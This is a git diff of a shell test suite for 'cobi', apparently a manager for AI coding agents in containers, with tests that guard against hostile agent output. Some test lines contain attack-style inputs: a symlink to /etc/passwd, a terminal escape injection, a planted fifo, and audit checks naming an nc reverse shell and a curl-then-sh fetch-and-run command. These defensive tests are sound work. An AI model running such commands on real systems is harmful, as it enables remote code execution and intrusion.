@@ -125,7 +125,8 @@ printf '{"state":"needs_input","ts":%s}' "$(date +%s)" > "$C/.task/status.json"
 check '[[ $(cobi ls) == *needs_input* ]]' "ls shows hook state"
 out=$(timeout 2 "$R/bin/cobi" watch </dev/null 2>&1 | head -c 4000 || true)
 check '[[ $out == *stopped* && $out == *t1* && $out == *"ai/t1"* ]]' "watch lists the task"
-mkdir -p "$tmp/fake"; printf '#!/bin/sh\necho %s\n' "'[{\"status\":\"Running\",\"last_used_at\":\"$(date -u +%FT%T).5Z\"}]'" > "$tmp/fake/incus"
+t1box=coi-$(printf %s "$C" | sha256sum | cut -c1-8)-1
+mkdir -p "$tmp/fake"; printf '#!/bin/sh\necho %s\n' "'[{\"name\":\"$t1box\",\"status\":\"Running\",\"last_used_at\":\"$(date -u +%FT%T).5Z\"}]'" > "$tmp/fake/incus"
 chmod +x "$tmp/fake/incus"
 printf '{"state":"idle","ts":%s}' "$(( $(date +%s) - 60 ))" > "$C/.task/status.json"
 check '[[ $(PATH=$tmp/fake:$PATH cobi ls) == *gone*RUNNING* ]]' "ls: a container restarted after the last hook has no agent"
@@ -135,6 +136,9 @@ printf '{"state":"\\u001b]0;pwned\\u0007"}' > "$C/.task/status.json"
 check '[[ $(cobi ls) != *pwned* && $(cobi ls) == *"?"* ]]' "ls never prints agent-written text"
 rm "$C/.task/status.json"; ln -s /etc/passwd "$C/.task/status.json"
 check '[[ $(cobi ls) != *root* ]]' "ls ignores a symlinked status file"
+rm "$C/.task/status.json"; mkfifo "$C/.task/status.json" "$C/.task/verdict.json"
+check '[[ $(timeout 5 "$R/bin/cobi" ls --json) == *t1* ]]' "ls does not wait on a fifo the agent planted"
+rm "$C/.task/verdict.json"
 rm "$C/.task/status.json"; printf '{"state":"idle","ts":"08"}' > "$C/.task/status.json"
 check '[[ $(cobi ls) == *idle* ]]' "ls survives a timestamp with a leading zero"
 rm "$C/.task/status.json"; ln -s /etc/passwd "$C/.task/status.json"
@@ -196,7 +200,7 @@ echo "$auto" > "$T1/senior-auto"
 check '[[ $(PATH=$tmp/bin:$PATH cobi senior t1 --auto) == *LGTM* && $(cat "$T1/senior") == "$tip 0" && $(cat "$T1/senior-auto") == $((auto + 1)) ]]' "auto senior runs when due, and is counted"
 old=$tip; echo e >> "$C/f"; git -C "$C" commit -qam unreviewed; tip=$(git -C "$C" rev-parse HEAD)
 echo "x 0" > "$T1/senior"; printf '{"sha":"%s","ship":true}' "$old" > "$C/.task/verdict.json"   # Ship, then one more commit
-due() { T=$T1 D=$C SENIOR_AUTO_MAX=6 SENIOR_ROUNDS=2 bash -c '. "$1/lib/senior.sh"; senior_due' _ "$R"; }
+due() { T=$T1 D=$C SENIOR_AUTO_MAX=6 SENIOR_ROUNDS=2 bash -c '. "$1/lib/core.sh"; . "$1/lib/senior.sh"; senior_due' _ "$R"; }
 check 'due' "a Ship on an older commit looks due before the senior checks the tip"
 PATH=$tmp/bin:$PATH cobi senior t1 --auto >/dev/null 2>&1   # no agent here to ask for the review
 check '! due && [[ $(cat "$T1/senior-unreviewed") == "$old" && $(cat "$T1/senior") == "x 0" ]]' "commits after the Ship: not due any more (no endless senior state), no senior run"
@@ -245,8 +249,14 @@ check '[[ $out == *"Reverse shell detected"*"↳ process (no snapshot of it): nc
 out=$(HOME=$tmp/home TZ=UTC timeout 2 "$R/bin/cobi" audit 2>&1 || true)
 check '[[ $out == *"Sigma rule matched"*"↳ process: curl -o x https://e.x && sh x"* && $out != *"running: uv sync"* ]]' "audit names the process coi points at, as the agent wrote the command"
 
+if [[ $(id -u) != 0 ]]; then   # a directory without write permission stands in for coi's chattr +i
+  L=$COBI_STATE/tasks/proj/t1/senior-clone/locked; mkdir -p "$L"; : > "$L/x"; chmod 555 "$L"
+  refused cobi rm t1
+  check '[[ -f $COBI_STATE/tasks/proj/t1/meta && -d $C && -n $(git for-each-ref refs/task) ]]' "rm: a senior clone it cannot delete leaves the task and its refs, to retry"
+  chmod 755 "$L"
+fi
 cobi rm t1 >/dev/null
-check '[[ ! -e $COBI_STATE/tasks/proj/t1 && -z $(git for-each-ref refs/task) ]]' "rm deletes clone and refs"
+check '[[ ! -e $COBI_STATE/tasks/proj/t1 && -z $(git for-each-ref refs/task) ]]' "rm deletes clone, senior clone and refs"
 
 cobi new t2 >/dev/null
 echo z >> "$COBI_STATE/tasks/proj/t2/clone/f"; git -C "$COBI_STATE/tasks/proj/t2/clone" commit -qam x
@@ -258,6 +268,7 @@ check '[[ ! -e $COBI_STATE/tasks/proj/t2 ]]' "rm --force drops unapplied work"
 mkdir -p "$tmp/go/bin"; printf '#!/bin/sh\n' > "$tmp/go/bin/go"; chmod +x "$tmp/go/bin/go"
 COBI_GOROOT=$tmp/go STATE=$COBI_STATE R=$R bash -c '. "$R/lib/core.sh"; coi_env'
 check '[[ $(grep -A2 "host = \"$tmp/go\"" "$COBI_STATE/coi.toml") == *"/opt/go"*"readonly = true"* ]]' "the host's Go is mounted read-only"
+check '[[ -z $(find "$COBI_STATE" -maxdepth 1 -name "coi*.toml.*") ]]' "coi_env renames its files into place, nothing left behind"
 COBI_GOROOT=$tmp/nogo STATE=$COBI_STATE R=$R bash -c '. "$R/lib/core.sh"; coi_env'
 check '! grep -q /opt/go "$COBI_STATE/coi.toml"' "no Go on the host, no mount"
 # Per project: cobi build makes cobi-<project> with its language versions, its manifests add their registries.
@@ -283,6 +294,8 @@ case \$1 in
 esac
 EOF
 for c in sudo column notify-send; do printf '#!/bin/sh\n' > "$tmp/img/$c"; done
+# The real interpreter: a mise shim on PATH stops working under the HOME that img() sets.
+ln -s "$(python3 -I -c 'import sys; print(sys.executable)')" "$tmp/img/python3"
 chmod +x "$tmp/img/incus" "$tmp/img/coi" "$tmp/img/sudo" "$tmp/img/column" "$tmp/img/notify-send"
 img() { HOME=$tmp/dochome PATH=$tmp/img:$PATH COBI_GOROOT=$tmp/go "$R/bin/cobi" "$@"; }
 git init -q --bare "$tmp/img-origin.git"
@@ -353,7 +366,9 @@ check '[[ $(img doctor) == *"ok    image $m for this project"* ]]' "doctor: the 
 echo 3.4.0 > .ruby-version; git commit -qam bump; git push -q origin main
 check '[[ $(img doctor) == *"warn  image $m: version files or coi/build.sh changed"*"ready:"* ]]' "doctor: a new version warns"
 mkdir -p "$tmp/nopy"; printf '#!/bin/sh\nexit 1\n' > "$tmp/nopy/python3"; chmod +x "$tmp/nopy/python3"
-check '[[ $(PATH=$tmp/nopy:$PATH img doctor) == *"needs python3 with tomllib"*"ready:"* ]]' "doctor: without python3 the image line says so, still ready"
+py=$(readlink "$tmp/img/python3"); ln -sfn "$tmp/nopy/python3" "$tmp/img/python3"   # img() puts $tmp/img first
+check '[[ $(img doctor) == *"needs python3 with tomllib"*"ready:"* ]]' "doctor: without python3 the image line says so, still ready"
+ln -sfn "$py" "$tmp/img/python3"
 # new and start keep an opted-in project's image current.
 run() { : > "$tmp/img/coi.log"; out=$(TMUX= COBI_NO_COI= img "$@" 2>&1) && rc=0 || rc=$?; did=$(cut -d' ' -f1 "$tmp/img/coi.log" | tr '\n' ' '); }
 run start k2
@@ -422,12 +437,10 @@ echo 3 > "$(clone docs)/.task/reviews"; echo 1 > "$COBI_STATE/tasks/proj/docs/se
 
 # Stand-ins: "old" has no container, login-fix has tmux window 2 and shows $tmp/screen.
 mkdir -p "$tmp/stubs" "$tmp/contract"
+running=$(for t in login-fix api docs; do printf '{"name":"%s","status":"Running","last_used_at":"%s.5Z"}\n' "$(box $t)" "$(date -u -d '1 hour ago' +%FT%T)"; done | jq -sc .)
 cat > "$tmp/stubs/incus" <<EOF2
 #!/bin/sh
-case "\$*" in
-  *$(box old)*) echo '[]' ;;
-  *) echo '[{"status":"Running","last_used_at":"$(date -u -d '1 hour ago' +%FT%T).5Z"}]' ;;
-esac
+echo '$running'
 EOF2
 cat > "$tmp/stubs/tmux" <<EOF2
 #!/bin/sh
